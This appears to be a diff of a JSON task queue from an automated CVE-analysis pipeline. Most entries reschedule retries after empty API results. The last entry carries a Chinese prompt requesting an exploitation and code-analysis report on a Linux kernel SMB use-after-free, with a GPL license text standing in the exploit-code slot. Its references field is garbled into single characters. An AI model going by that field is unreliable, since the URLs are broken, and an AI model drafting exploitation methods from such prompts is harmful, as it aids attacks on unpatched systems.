@@ -10,7 +10,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521045.4737258,
     "last_attempt": 1795521191.0167048,
-    "next_attempt": 1796061258.9933043,
+    "next_attempt": 1796112772.4337683,
     "metadata": {},
     "task_id": "task_CVE-2026-135720_1795521045",
     "required_result_fields": [
@@ -39,7 +39,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521051.111444,
     "last_attempt": 1795521221.1834702,
-    "next_attempt": 1796061293.524065,
+    "next_attempt": 1796112786.601538,
     "metadata": {},
     "task_id": "task_CVE-2026-135711_1795521051",
     "required_result_fields": [
@@ -68,7 +68,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521060.794303,
     "last_attempt": 1795521231.1996083,
-    "next_attempt": 1796061276.2557518,
+    "next_attempt": 1796112762.3445399,
     "metadata": {},
     "task_id": "task_CVE-2026-135708_1795521060",
     "required_result_fields": [
@@ -97,7 +97,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521066.360328,
     "last_attempt": 1795521236.4337125,
-    "next_attempt": 1796061268.9820964,
+    "next_attempt": 1796112793.431282,
     "metadata": {},
     "task_id": "task_CVE-2026-135715_1795521066",
     "required_result_fields": [
@@ -126,7 +126,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521073.6020098,
     "last_attempt": 1795521231.2706194,
-    "next_attempt": 1796061249.1654959,
+    "next_attempt": 1796112819.3731234,
     "metadata": {},
     "task_id": "task_CVE-2026-135713_1795521073",
     "required_result_fields": [
@@ -155,7 +155,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521079.057158,
     "last_attempt": 1795521236.4347024,
-    "next_attempt": 1796061284.898593,
+    "next_attempt": 1796112781.1807618,
     "metadata": {},
     "task_id": "task_CVE-2026-135718_1795521079",
     "required_result_fields": [
@@ -184,7 +184,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521084.740142,
     "last_attempt": 1795521251.5582612,
-    "next_attempt": 1796061264.3370912,
+    "next_attempt": 1796112799.060594,
     "metadata": {},
     "task_id": "task_CVE-2026-135706_1795521084",
     "required_result_fields": [
@@ -213,7 +213,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521518.183025,
     "last_attempt": 1795521664.026886,
-    "next_attempt": 1796061287.3560243,
+    "next_attempt": 1796112786.9089932,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795521518",
     "required_result_fields": [
@@ -242,7 +242,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521945.0712733,
     "last_attempt": 1795556863.0835755,
-    "next_attempt": 1796061240.3411689,
+    "next_attempt": 1796112823.508973,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795521945",
     "required_result_fields": [
@@ -271,7 +271,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795521950.7023182,
     "last_attempt": 1795556868.1391923,
-    "next_attempt": 1796061243.3783438,
+    "next_attempt": 1796112815.100743,
     "metadata": {},
     "task_id": "task_CVE-2026-135705_1795521950",
     "required_result_fields": [
@@ -300,7 +300,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795556712.359489,
     "last_attempt": 1795556903.233012,
-    "next_attempt": 1796061252.1252217,
+    "next_attempt": 1796112776.278291,
     "metadata": {},
     "task_id": "task_CVE-2026-135703_1795556712",
     "required_result_fields": [
@@ -329,7 +329,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557038.1258068,
     "last_attempt": 1795557193.6589205,
-    "next_attempt": 1796061252.5625277,
+    "next_attempt": 1796112800.9948587,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795557038",
     "required_result_fields": [
@@ -358,7 +358,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557357.0443423,
     "last_attempt": 1795619573.2514024,
-    "next_attempt": 1796061257.5189998,
+    "next_attempt": 1796112810.3149357,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795557357",
     "required_result_fields": [
@@ -387,7 +387,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557362.7720554,
     "last_attempt": 1795619578.2812724,
-    "next_attempt": 1796061243.2970438,
+    "next_attempt": 1796112824.1028678,
     "metadata": {},
     "task_id": "task_CVE-2026-135721_1795557362",
     "required_result_fields": [
@@ -416,7 +416,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557384.1411192,
     "last_attempt": 1795619573.2560759,
-    "next_attempt": 1796061288.8924565,
+    "next_attempt": 1796112767.9616551,
     "metadata": {},
     "task_id": "task_CVE-2026-114938_1795557384",
     "required_result_fields": [
@@ -445,7 +445,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557394.530338,
     "last_attempt": 1795619568.2429726,
-    "next_attempt": 1796061282.8091824,
+    "next_attempt": 1796112789.6672063,
     "metadata": {},
     "task_id": "task_CVE-2026-111497_1795557394",
     "required_result_fields": [
@@ -474,7 +474,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557414.442144,
     "last_attempt": 1795619578.2836401,
-    "next_attempt": 1796061268.2748897,
+    "next_attempt": 1796112760.5894597,
     "metadata": {},
     "task_id": "task_CVE-2026-119618_1795557414",
     "required_result_fields": [
@@ -503,7 +503,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557423.825175,
     "last_attempt": 1795650986.4454489,
-    "next_attempt": 1796061298.5046222,
+    "next_attempt": 1796112822.715345,
     "metadata": {},
     "task_id": "task_CVE-2026-109619_1795557423",
     "required_result_fields": [
@@ -532,7 +532,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795557428.6249135,
     "last_attempt": 1795619593.3516169,
-    "next_attempt": 1796061237.6039312,
+    "next_attempt": 1796112764.6586587,
     "metadata": {},
     "task_id": "task_CVE-2026-135709_1795557428",
     "required_result_fields": [
@@ -561,7 +561,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795581806.7024379,
     "last_attempt": 1795650986.495084,
-    "next_attempt": 1796061263.8065343,
+    "next_attempt": 1796112777.5237944,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795581806",
     "required_result_fields": [
@@ -590,7 +590,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795581838.5550106,
     "last_attempt": 1795650991.6848812,
-    "next_attempt": 1796061292.2106369,
+    "next_attempt": 1796112768.3237646,
     "metadata": {},
     "task_id": "task_CVE-2026-132165_1795581838",
     "required_result_fields": [
@@ -619,7 +619,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795619548.2222488,
     "last_attempt": 1795651031.9832268,
-    "next_attempt": 1796061251.5094728,
+    "next_attempt": 1796112775.0614512,
     "metadata": {},
     "task_id": "task_CVE-2026-135212_1795619548",
     "required_result_fields": [
@@ -648,7 +648,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795619605.0777318,
     "last_attempt": 1795651072.1436646,
-    "next_attempt": 1796061259.3675041,
+    "next_attempt": 1796112805.2101166,
     "metadata": {},
     "task_id": "task_CVE-2026-135089_1795619605",
     "required_result_fields": [
@@ -677,7 +677,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795651376.3602355,
     "last_attempt": 1795651532.268025,
-    "next_attempt": 1796061253.537791,
+    "next_attempt": 1796112775.6590042,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795651376",
     "required_result_fields": [
@@ -706,7 +706,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795651843.0831754,
     "last_attempt": 1795673073.75626,
-    "next_attempt": 1796061236.6722984,
+    "next_attempt": 1796112769.466178,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795651843",
     "required_result_fields": [
@@ -735,7 +735,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795651848.8560002,
     "last_attempt": 1795673108.8550436,
-    "next_attempt": 1796061257.2868528,
+    "next_attempt": 1796112805.4563408,
     "metadata": {},
     "task_id": "task_CVE-2026-123158_1795651848",
     "required_result_fields": [
@@ -764,7 +764,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795651855.519337,
     "last_attempt": 1795673123.9698071,
-    "next_attempt": 1796061283.0777206,
+    "next_attempt": 1796112779.4239724,
     "metadata": {},
     "task_id": "task_CVE-2026-137084_1795651855",
     "required_result_fields": [
@@ -793,7 +793,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795651861.1750329,
     "last_attempt": 1795673113.8908792,
-    "next_attempt": 1796061264.3614197,
+    "next_attempt": 1796112820.9165747,
     "metadata": {},
     "task_id": "task_CVE-2026-131827_1795651861",
     "required_result_fields": [
@@ -822,7 +822,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795672964.8499217,
     "last_attempt": 1795673154.564724,
-    "next_attempt": 1796061270.3108435,
+    "next_attempt": 1796112819.8720138,
     "metadata": {},
     "task_id": "task_CVE-2026-136950_1795672964",
     "required_result_fields": [
@@ -851,7 +851,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795672971.7695956,
     "last_attempt": 1795673149.2434244,
-    "next_attempt": 1796061256.275369,
+    "next_attempt": 1796112767.055201,
     "metadata": {},
     "task_id": "task_CVE-2026-137308_1795672971",
     "required_result_fields": [
@@ -880,7 +880,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795673617.3020585,
     "last_attempt": 1795673763.636318,
-    "next_attempt": 1796061280.5465407,
+    "next_attempt": 1796112787.2457013,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795673617",
     "required_result_fields": [
@@ -909,7 +909,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795674222.700887,
     "last_attempt": 1795714124.5860903,
-    "next_attempt": 1796061280.542355,
+    "next_attempt": 1796112801.9269593,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795674222",
     "required_result_fields": [
@@ -938,7 +938,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795674229.3194401,
     "last_attempt": 1795714155.1048043,
-    "next_attempt": 1796061282.8457243,
+    "next_attempt": 1796112773.437373,
     "metadata": {},
     "task_id": "task_CVE-2026-137305_1795674229",
     "required_result_fields": [
@@ -967,7 +967,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795674236.0681393,
     "last_attempt": 1795714149.819499,
-    "next_attempt": 1796061276.027042,
+    "next_attempt": 1796112781.1513753,
     "metadata": {},
     "task_id": "task_CVE-2026-137306_1795674236",
     "required_result_fields": [
@@ -996,7 +996,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795674243.416097,
     "last_attempt": 1795714160.2072861,
-    "next_attempt": 1796061241.2343125,
+    "next_attempt": 1796112811.9203165,
     "metadata": {},
     "task_id": "task_CVE-2026-137070_1795674243",
     "required_result_fields": [
@@ -1025,7 +1025,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795714546.2590694,
     "last_attempt": 1795714717.6693878,
-    "next_attempt": 1796061264.7623277,
+    "next_attempt": 1796112809.243484,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795714546",
     "required_result_fields": [
@@ -1054,7 +1054,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795715096.429304,
     "last_attempt": 1795742495.4584548,
-    "next_attempt": 1796061243.5676322,
+    "next_attempt": 1796112789.960178,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795715096",
     "required_result_fields": [
@@ -1083,7 +1083,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795742953.1994455,
     "last_attempt": 1795743124.4992247,
-    "next_attempt": 1796061240.6116102,
+    "next_attempt": 1796112761.7931604,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795742953",
     "required_result_fields": [
@@ -1112,7 +1112,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795743557.446669,
     "last_attempt": 1795774949.4302135,
-    "next_attempt": 1796061236.8290427,
+    "next_attempt": 1796112795.7939107,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795743557",
     "required_result_fields": [
@@ -1141,7 +1141,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795743564.9098692,
     "last_attempt": 1795774924.3572977,
-    "next_attempt": 1796061251.616228,
+    "next_attempt": 1796112789.7970273,
     "metadata": {},
     "task_id": "task_CVE-2026-98260_1795743564",
     "required_result_fields": [
@@ -1170,7 +1170,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795775257.2477589,
     "last_attempt": 1795775413.7245228,
-    "next_attempt": 1796061269.812542,
+    "next_attempt": 1796112820.3995414,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795775257",
     "required_result_fields": [
@@ -1199,7 +1199,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795775728.3677423,
     "last_attempt": 1795808826.644424,
-    "next_attempt": 1796061259.1789687,
+    "next_attempt": 1796112766.3218048,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795775728",
     "required_result_fields": [
@@ -1228,7 +1228,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795775733.7148595,
     "last_attempt": 1795808837.1555736,
-    "next_attempt": 1796061251.8767967,
+    "next_attempt": 1796112771.79133,
     "metadata": {},
     "task_id": "task_CVE-2025-3248_1795775733",
     "required_result_fields": [
@@ -1257,7 +1257,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795775738.276361,
     "last_attempt": 1795808826.7601998,
-    "next_attempt": 1796061275.7052486,
+    "next_attempt": 1796112802.1772678,
     "metadata": {},
     "task_id": "task_CVE-2026-99362_1795775738",
     "required_result_fields": [
@@ -1286,7 +1286,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795775743.702597,
     "last_attempt": 1795808842.9135654,
-    "next_attempt": 1796061274.887688,
+    "next_attempt": 1796112769.1374588,
     "metadata": {},
     "task_id": "task_CVE-2026-99312_1795775743",
     "required_result_fields": [
@@ -1315,7 +1315,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795775748.8423564,
     "last_attempt": 1795808831.848027,
-    "next_attempt": 1796061237.575546,
+    "next_attempt": 1796112803.045128,
     "metadata": {},
     "task_id": "task_CVE-2026-132779_1795775748",
     "required_result_fields": [
@@ -1344,7 +1344,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795809129.5158901,
     "last_attempt": 1795809280.989803,
-    "next_attempt": 1796061299.4787207,
+    "next_attempt": 1796112820.3161838,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795809129",
     "required_result_fields": [
@@ -1373,7 +1373,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795809571.3816519,
     "last_attempt": 1795864329.4116771,
-    "next_attempt": 1796061241.7894378,
+    "next_attempt": 1796112764.574552,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795809571",
     "required_result_fields": [
@@ -1402,7 +1402,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795832640.4939964,
     "last_attempt": 1795864339.8231664,
-    "next_attempt": 1796061239.9405403,
+    "next_attempt": 1796112776.5483015,
     "metadata": {},
     "task_id": "task_CVE-2026-133742_1795832640",
     "required_result_fields": [
@@ -1431,7 +1431,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795832645.514506,
     "last_attempt": 1795864339.824602,
-    "next_attempt": 1796061299.700563,
+    "next_attempt": 1796112814.2550488,
     "metadata": {},
     "task_id": "task_CVE-2026-98260_1795832645",
     "required_result_fields": [
@@ -1460,7 +1460,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795864185.8235257,
     "last_attempt": 1795864340.044687,
-    "next_attempt": 1796061258.6037598,
+    "next_attempt": 1796112821.7585638,
     "metadata": {},
     "task_id": "task_CVE-2026-99362_1795864185",
     "required_result_fields": [
@@ -1489,7 +1489,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795864857.6248302,
     "last_attempt": 1795865029.8274503,
-    "next_attempt": 1796061259.979068,
+    "next_attempt": 1796112768.782486,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795864857",
     "required_result_fields": [
@@ -1518,7 +1518,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795865506.5652506,
     "last_attempt": 1795893854.6179125,
-    "next_attempt": 1796061238.7212188,
+    "next_attempt": 1796112819.975751,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795865506",
     "required_result_fields": [
@@ -1547,7 +1547,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795893690.5060241,
     "last_attempt": 1795893880.4105837,
-    "next_attempt": 1796061265.8783236,
+    "next_attempt": 1796112788.9295049,
     "metadata": {},
     "task_id": "task_CVE-2026-99362_1795893690",
     "required_result_fields": [
@@ -1576,7 +1576,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795893695.4783201,
     "last_attempt": 1795893870.0621789,
-    "next_attempt": 1796061240.022008,
+    "next_attempt": 1796112808.464077,
     "metadata": {},
     "task_id": "task_CVE-2026-137907_1795893695",
     "required_result_fields": [
@@ -1605,7 +1605,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795894525.850351,
     "last_attempt": 1795894698.2297847,
-    "next_attempt": 1796061277.3193283,
+    "next_attempt": 1796112791.3288665,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795894525",
     "required_result_fields": [
@@ -1634,7 +1634,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795895326.1682215,
     "last_attempt": 1795995232.4854805,
-    "next_attempt": 1796061278.1550274,
+    "next_attempt": 1796112816.7866397,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795895326",
     "required_result_fields": [
@@ -1663,7 +1663,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795913818.638497,
     "last_attempt": 1795995227.4523568,
-    "next_attempt": 1796061264.1786387,
+    "next_attempt": 1796112819.552469,
     "metadata": {},
     "task_id": "task_CVE-2026-99362_1795913818",
     "required_result_fields": [
@@ -1692,7 +1692,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795940157.5456266,
     "last_attempt": 1795995217.3778455,
-    "next_attempt": 1796061285.711261,
+    "next_attempt": 1796112811.933867,
     "metadata": {},
     "task_id": "task_CVE-2026-43499_1795940157",
     "required_result_fields": [
@@ -1721,7 +1721,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795972818.3148656,
     "last_attempt": 1795995252.8245583,
-    "next_attempt": 1796061278.6299143,
+    "next_attempt": 1796112787.4326906,
     "metadata": {},
     "task_id": "task_CVE-2026-43284_1795972818",
     "required_result_fields": [
@@ -1750,7 +1750,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795972824.4813492,
     "last_attempt": 1795995242.5222688,
-    "next_attempt": 1796061243.1147635,
+    "next_attempt": 1796112794.410849,
     "metadata": {},
     "task_id": "task_CVE-2026-114509_1795972824",
     "required_result_fields": [
@@ -1779,7 +1779,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795995085.4177563,
     "last_attempt": 1795995267.9117882,
-    "next_attempt": 1796061239.2636175,
+    "next_attempt": 1796112778.0403397,
     "metadata": {},
     "task_id": "task_CVE-2026-113425_1795995085",
     "required_result_fields": [
@@ -1808,7 +1808,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795995637.8953257,
     "last_attempt": 1795995789.3340359,
-    "next_attempt": 1796061273.2594037,
+    "next_attempt": 1796112788.050942,
     "metadata": {},
     "task_id": "task_CVE-2026-109618_1795995637",
     "required_result_fields": [
@@ -1837,7 +1837,7 @@
     "last_error": "API返回空结果",
     "created_at": 1795996170.4348478,
     "last_attempt": 1796015814.493978,
-    "next_attempt": 1796061140.9303527,
+    "next_attempt": 1796112666.903455,
     "metadata": {},
     "task_id": "task_CVE-2026-132825_1795996170",
     "required_result_fields": [
@@ -1866,7 +1866,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796015803.9559553,
     "last_attempt": 1796015821.8232079,
-    "next_attempt": 1796061128.324995,
+    "next_attempt": 1796112652.2155628,
     "metadata": {},
     "task_id": "task_CVE-2026-138445_1796015803",
     "required_result_fields": [
@@ -1887,15 +1887,15 @@
   {
     "cve_id": "CVE-2026-98171",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-98171\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"In the Linux kernel, the following vulnerability has been resolved:\\n\\nsmb: client: fix next_buffer UAF and NextCommand bounds in compound PDUs\\n\\nFix several related bounds checking and pointer lifecycle issues in\\nreceive_encrypted_standard()'s handling of compound encrypted frames:\\n\\n- Clear next_buffer after assigning it to server->bigbuf. A stale\\n  next_buffer pointer can lead to a use-after-free on subsequent\\n  error paths.\\n- Update pdu_length to the decrypted plaintext size (buf_size). Using\\n  the pre-decryption length allows NextCommand to point into stale\\n  ciphertext residue.\\n- Reject next_cmd values smaller than MID_HEADER_SIZE(server).\\n- Fix an integer overflow in the upper bound check by verifying\\n  pdu_length - next_cmd < MID_HEADER_SIZE(server), ensuring the\\n  trailing slice is large enough for a header.\", \"\\u6807\\u9898: \\u5185\\u6838SMB\\u5ba2\\u6237\\u7aefUAF\\u6f0f\\u6d1e\"], \"published_date\": \"2026-10-06T09:17:58.773\", \"last_modified_date\": \"2026-10-30T13:21:11.360\", \"cvss_score\": 8.8, \"severity\": \"HIGH\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"0\", \"5\", \"7\", \"6\", \"2\", \"c\", \"5\", \"b\", \"c\", \"1\", \"c\", \"f\", \"d\", \"c\", \"a\", \"c\", \"3\", \"6\", \"7\", \"4\", \"7\", \"9\", \"9\", \"4\", \"f\", \"d\", \"e\", \"2\", \"c\", \"0\", \"4\", \"3\", \"8\", \"7\", \"a\", \"4\", \"5\", \"7\", \"f\", \"1\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"1\", \"e\", \"d\", \"2\", \"9\", \"f\", \"7\", \"a\", \"0\", \"3\", \"4\", \"1\", \"7\", \"b\", \"4\", \"0\", \"5\", \"f\", \"3\", \"8\", \"c\", \"0\", \"9\", \"c\", \"f\", \"e\", \"0\", \"4\", \"1\", \"2\", \"4\", \"8\", \"8\", \"3\", \"1\", \"2\", \"7\", \"b\", \"5\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"4\", \"9\", \"1\", \"e\", \"3\", \"3\", \"1\", \"4\", \"4\", \"d\", \"e\", \"e\", \"8\", \"7\", \"2\", \"c\", \"f\", \"f\", \"d\", \"a\", \"2\", \"0\", \"7\", \"f\", \"6\", \"f\", \"c\", \"b\", \"0\", \"9\", \"2\", \"6\", \"0\", \"7\", \"2\", \"8\", \"f\", \"8\", \"0\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"7\", \"2\", \"e\", \"a\", \"e\", \"f\", \"1\", \"f\", \"3\", \"7\", \"a\", \"3\", \"b\", \"6\", \"b\", \"e\", \"c\", \"1\", \"1\", \"c\", \"3\", \"4\", \"2\", \"7\", \"3\", \"6\", \"8\", \"3\", \"4\", \"d\", \"c\", \"3\", \"7\", \"0\", \"7\", \"b\", \"e\", \"3\", \"e\", \"4\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"7\", \"f\", \"0\", \"2\", \"2\", \"8\", \"6\", \"7\", \"e\", \"c\", \"9\", \"f\", \"0\", \"1\", \"6\", \"6\", \"a\", \"0\", \"b\", \"4\", \"4\", \"0\", \"0\", \"3\", \"8\", \"5\", \"b\", \"b\", \"6\", \"0\", \"1\", \"b\", \"1\", \"c\", \"6\", \"b\", \"2\", \"c\", \"7\", \"5\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"8\", \"5\", \"8\", \"d\", \"5\", \"a\", \"c\", \"2\", \"2\", \"c\", \"b\", \"8\", \"8\", \"9\", \"2\", \"6\", \"6\", \"9\", \"9\", \"3\", \"e\", \"7\", \"6\", \"7\", \"0\", \"f\", \"9\", \"f\", \"0\", \"c\", \"4\", \"f\", \"4\", \"a\", \"e\", \"e\", \"d\", \"d\", \"7\", \"8\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"8\", \"7\", \"4\", \"9\", \"9\", \"4\", \"6\", \"5\", \"7\", \"9\", \"7\", \"0\", \"8\", \"e\", \"a\", \"0\", \"d\", \"3\", \"3\", \"9\", \"0\", \"3\", \"4\", \"b\", \"b\", \"7\", \"f\", \"4\", \"2\", \"3\", \"a\", \"6\", \"7\", \"d\", \"b\", \"e\", \"8\", \"9\", \"c\", \"f\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"9\", \"6\", \"c\", \"4\", \"3\", \"6\", \"e\", \"4\", \"b\", \"0\", \"1\", \"0\", \"7\", \"1\", \"1\", \"4\", \"5\", \"2\", \"b\", \"2\", \"8\", \"7\", \"2\", \"5\", \"5\", \"8\", \"9\", \"3\", \"8\", \"f\", \"4\", \"e\", \"f\", \"2\", \"7\", \"6\", \"4\", \"9\", \"2\", \"a\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/08d9d6a8b51a0b4725053aa2d92ae4f8/LICENSE\n---\n\t\t    GNU GENERAL PUBLIC LICENSE\n\t\t       Version 2, June 1991\n\n Copyright (C) 1989, 1991 Free Software Foundation, Inc.\n                       51 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA\n Everyone is permitted to copy and distribute verbatim copies\n of this license document, but changing it is not allowed.\n\n\t\t\t    Preamble\n\n  The licenses for most software are designed to take away your\nfreedom to share and change it.  By contrast, the GNU General Public\nLicense is intended to guarantee your freedom to share and change free\nsoftware--to make sure the software is free for all its users.  This\nGeneral Public License applies to most of the Free Software\nFoundation's software and to any other program whose authors commit to\nusing it.  (Some other Free Software Foundation software is covered by\nthe GNU Library General Public License instead.)  You can apply it to\nyour programs, too.\n\n  When we speak of free software, we are referring to freedom, not\nprice.  Our General Public Licenses are designed to make sure that you\nhave the freedom to distribute copies of free software (and charge for\nthis service if you wish), that you receive source code or can get it\nif you want it, that you can change the software or use pieces of it\nin new free programs; and that you know you can do these things.\n\n  To protect your rights, we need to make restrictions that forbid\nanyone to deny you these rights or to ask you to surrender the rights.\nThese restrictions translate to certain responsibilities for you if you\ndistribute copies of the software, or if you modify it.\n\n  For example, if you distribute copies of such a program, whether\ngratis or for a fee, you must give the recipients all the rights that\nyou have.  You must make sure that they, too, receive or can get the\nsource code.  And you must show them these terms so they know their\nrights.\n\n  We protect your rights with two steps: (1) copyright the software, and\n(2) offer you this license which gives you legal permission to copy,\ndistribute and/or modify the software.\n\n  Also, for each author's protection and ours, we want to make certain\nthat everyone understands that there is no warranty for this free\nsoftware.  If the software is modified by someone else and passed on, we\nwant its recipients to know that what they have is not the original, so\nthat any problems introduced by others will not reflect on the original\nauthors' reputations.\n\n  Finally, any free program is threatened constantly by software\npatents.  We wish to avoid the danger that redistributors of a free\nprogram will individually obtain patent licenses, in effect making the\nprogram proprietary.  To prevent this, we have made it clear that any\npatent must be licensed for everyone's free use or not licensed at all.\n\n  The precise terms and conditions for copying, distribution and\nmodification follow.\n\f\n\t\t    GNU GENERAL PUBLIC LICENSE\n   TERMS AND CONDITIONS FOR COPYING, DISTRIBUTION AND MODIFICATION\n\n  0. This License applies to any program or other work which contains\na notice placed by the copyright holder saying it may be distributed\nunder the terms of this General Public License.  The \"Program\", below,\nrefers to any such program or work, and a \"work based on the Program\"\nmeans either the Program or any derivative work under copyright law:\nthat is to say, a work containing the Program or a portion of it,\neither verbatim or with modifications and/or translated into another\nlanguage.  (Hereinafter, translation is included without limitation in\nthe term \"modification\".)  Each licensee is addressed as \"you\".\n\nActivities other than copying, distribution and modification are not\ncovered by this License; they are outside its scope.  The act of\nrunning the Program is not restricted, and the output from the Program\nis covered only if its contents constitute a work based on the\nProgram (independent of having been made by running the Program).\nWhether that is true depends on what the Program does.\n\n  1. You may copy and distribute verbatim copies of the Program's\nsource code as you receive it, in any medium, provided that you\nconspicuously and appropriately publish on each copy an 